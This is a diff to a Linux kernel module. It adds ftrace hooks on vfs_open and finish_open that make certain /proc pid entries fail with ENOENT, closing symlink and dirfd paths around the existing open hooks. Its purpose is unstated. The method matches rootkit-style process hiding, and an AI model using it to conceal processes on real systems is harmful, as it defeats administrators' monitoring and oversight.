@@ -2104,10 +2104,34 @@ NCH_K_DENY1(compat_utimes, di)
 NCH_K_DENY1(compat_futimesat, di)
 NCH_K_DENY1(compat_utimensat, di)
 
+/* Resolved-path backstop for open aliases (symlinks, dirfd/cwd) that
+ * bypass the raw-string hooks. vfs_open (4.4) takes const struct path *
+ * in arg1; finish_open (3.10/4.4) takes the dentry in arg2. */
+static int (*kp_vfs_open)(struct pt_regs *);
+static notrace int kpf_vfs_open(struct pt_regs *regs)
+{
+    const struct path *path = (const struct path *)regs->di;
+
+    if (path && nch_dentry_hidden_proc_pid(path->dentry))
+        return -ENOENT;
+    return 0;
+}
+static int (*kp_finish_open)(struct pt_regs *);
+static notrace int kpf_finish_open(struct pt_regs *regs)
+{
+    struct dentry *dentry = (struct dentry *)regs->si;
+
+    if (dentry && nch_dentry_hidden_proc_pid(dentry))
+        return -ENOENT;
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
     HOOK("sys_open",    hook_open_arg1, NULL),
     HOOK("sys_openat",  hook_open_arg2, NULL),
     HOOK("sys_creat",   hook_creat_arg1, NULL),
+    HOOK("vfs_open",    kpf_vfs_open, &kp_vfs_open),
+    HOOK("finish_open", kpf_finish_open, &kp_finish_open),
     /* second tier — see the comment above */
     HOOK("sys_link",            kpf_link,            &kp_link),
     HOOK("sys_statfs",          kpf_statfs,          &kp_statfs),
